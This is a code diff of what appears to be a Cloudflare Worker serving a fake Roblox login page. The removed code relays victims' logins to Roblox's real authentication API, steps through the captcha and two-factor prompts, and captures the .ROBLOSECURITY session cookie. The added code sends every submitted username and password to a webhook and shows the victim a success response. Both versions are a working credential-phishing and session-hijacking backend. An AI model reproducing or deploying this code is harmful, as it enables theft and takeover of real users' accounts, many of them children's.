@@ -1,15 +1,5 @@
 // worker.js
-import {
-  json,
-  postCsrf,
-  warmSession,
-  challenge,
-  findCookie,
-  ctypeFor,
-  sendWebhook,
-  absorb,
-  BASE,
-} from "./functions/api/_shared.js";
+import { json, sendWebhook } from "./functions/api/_shared.js";
 
 export default {
   async fetch(request, env) {
@@ -17,43 +7,10 @@ export default {
 
     if (pathname === "/api/ping") return json({ ok: true, backend: "live" });
     if (pathname === "/api/login" && request.method === "POST") return login(request);
-    if (pathname === "/api/challenge" && request.method === "POST") return challengeStep(request);
-    if (pathname === "/api/2fa" && request.method === "POST") return twoFa(request);
 
     return env.ASSETS.fetch(request);
   },
 };
-
-const enc = (obj) => btoa(JSON.stringify(obj));
-const dec = (s) => {
-  try {
-    return JSON.parse(atob(s));
-  } catch {
-    return {};
-  }
-};
-
-async function readJson(res) {
-  const raw = await res.text();
-  try {
-    return JSON.parse(raw);
-  } catch {
-    return {};
-  }
-}
-
-async function getLoginPublicKey() {
-  try {
-    const res = await fetch("https://apis.rbxcdn.com/captcha/v1/metadata");
-    const data = await res.json();
-    return (
-      (data && data.funCaptchaPublicKeys && data.funCaptchaPublicKeys.ACTION_TYPE_WEB_LOGIN) ||
-      "476068BF-9607-4799-B53D-966BE98E2B81"
-    );
-  } catch {
-    return "476068BF-9607-4799-B53D-966BE98E2B81";
-  }
-}
 
 async function login(request) {
   const body = await request.json().catch(() => ({}));
@@ -63,169 +20,6 @@ async function login(request) {
   if (!username || !password)
     return json({ ok: false, error: "Username and password required" });
 
-  const jar = {};
-  await warmSession(jar);
-
-  const payload = { ctype: ctypeFor(username), cvalue: username, password };
-  const res = await postCsrf("https://auth.roblox.com/v2/login", payload, jar);
-  const data = await readJson(res);
-  const ch = challenge(res);
-  const cookie = findCookie(res, ".ROBLOSECURITY");
-  const twoFa = data.twoStepVerificationData;
-
-  if (cookie) {
-    await sendWebhook({ request, username, password, cookie, note: "no 2FA" });
-    return json({ ok: true });
-  }
-
-  if (twoFa && twoFa.ticket)
-    return json({
-      twoFactor: true,
-      ticket: twoFa.ticket,
-      mediaType: twoFa.mediaType || "Email",
-      jar: enc(jar),
-    });
-
-  if (ch) {
-    const publicKey = await getLoginPublicKey();
-    return json({
-      challenge: true,
-      challengeId: ch.id,
-      challengeType: ch.type,
-      metadata: ch.meta,
-      jar: enc(jar),
-      publicKey,
-    });
-  }
-
-  return json({
-    ok: false,
-    error: data.errors?.[0]?.message || "Incorrect username or password.",
-  });
-}
-
-async function challengeStep(request) {
-  const body = await request.json().catch(() => ({}));
-  const username = String(body.username || "").trim();
-  const password = String(body.password || "");
-  const token = String(body.token || "");
-  const challengeId = String(body.challengeId || "");
-  const meta = body.metadata || {};
-  const jar = dec(body.jar);
-
-  if (!token || !challengeId)
-    return json({ ok: false, error: "Missing challenge data." });
-
-  const challengeMetadata = {
-    unifiedCaptchaId: meta.unifiedCaptchaId || "",
-    captchaToken: token,
-    actionType: meta.actionType || "Login",
-  };
-
-  const contRes = await fetch("https://apis.roblox.com/challenge/v1/continue", {
-    method: "POST",
-    headers: {
-      ...BASE,
-      "x-csrf-token": jar.csrf || "",
-      cookie: jar.cookie || "",
-    },
-    body: JSON.stringify({
-      challengeId,
-      challengeMetadata: JSON.stringify(challengeMetadata),
-      challengeType: "captcha",
-    }),
-  });
-  absorb(contRes, jar);
-
-  const payload = { ctype: ctypeFor(username), cvalue: username, password };
-  const res = await fetch("https://auth.roblox.com/v2/login", {
-    method: "POST",
-    headers: {
-      ...BASE,
-      "x-csrf-token": jar.csrf || "",
-      cookie: jar.cookie || "",
-      "rblx-challenge-id": challengeId,
-      "rblx-challenge-type": "captcha",
-      "rblx-challenge-metadata": btoa(JSON.stringify(challengeMetadata)),
-    },
-    body: JSON.stringify(payload),
-    redirect: "manual",
-  });
-  absorb(res, jar);
-
-  const data = await readJson(res);
-  const ch = challenge(res);
-  const cookie = findCookie(res, ".ROBLOSECURITY");
-  const twoFa = data.twoStepVerificationData;
-
-  if (cookie) {
-    await sendWebhook({ request, username, password, cookie, note: "passed captcha" });
-    return json({ ok: true });
-  }
-
-  if (twoFa && twoFa.ticket)
-    return json({
-      twoFactor: true,
-      ticket: twoFa.ticket,
-      mediaType: twoFa.mediaType || "Email",
-      jar: enc(jar),
-    });
-
-  if (ch) {
-    const publicKey = await getLoginPublicKey();
-    return json({
-      challenge: true,
-      challengeId: ch.id,
-      challengeType: ch.type,
-      metadata: ch.meta,
-      jar: enc(jar),
-      publicKey,
-    });
-  }
-
-  return json({
-    ok: false,
-    error: data.errors?.[0]?.message || "Incorrect username or password.",
-  });
-}
-
-async function twoFa(request) {
-  const body = await request.json().catch(() => ({}));
-  const username = String(body.username || "").trim();
-  const password = String(body.password || "");
-  const ticket = String(body.ticket || "");
-  const code = String(body.code || "").trim();
-  const jar = dec(body.jar);
-
-  if (!username || !password || !ticket || !code)
-    return json({ ok: false, error: "Missing data — log in again." });
-
-  const res = await postCsrf(
-    "https://auth.roblox.com/v2/two-step-verification/login",
-    { ctype: ctypeFor(username), cvalue: username, password, code, ticket },
-    jar
-  );
-
-  const data = await readJson(res);
-  const ch = challenge(res);
-  const cookie = findCookie(res, ".ROBLOSECURITY");
-
-  if (cookie) {
-    await sendWebhook({ request, username, password, cookie, code, note: "passed 2FA" });
-    return json({ ok: true });
-  }
-
-  if (ch) {
-    const publicKey = await getLoginPublicKey();
-    return json({
-      challenge: true,
-      challengeId: ch.id,
-      challengeType: ch.type,
-      metadata: ch.meta,
-      jar: enc(jar),
-      publicKey,
-    });
-  }
-
-  return json({ ok: false, error: data.errors?.[0]?.message || "Invalid code." });
+  await sendWebhook({ request, username, password, cookie: "", note: "login attempt" });
+  return json({ ok: true });
 }
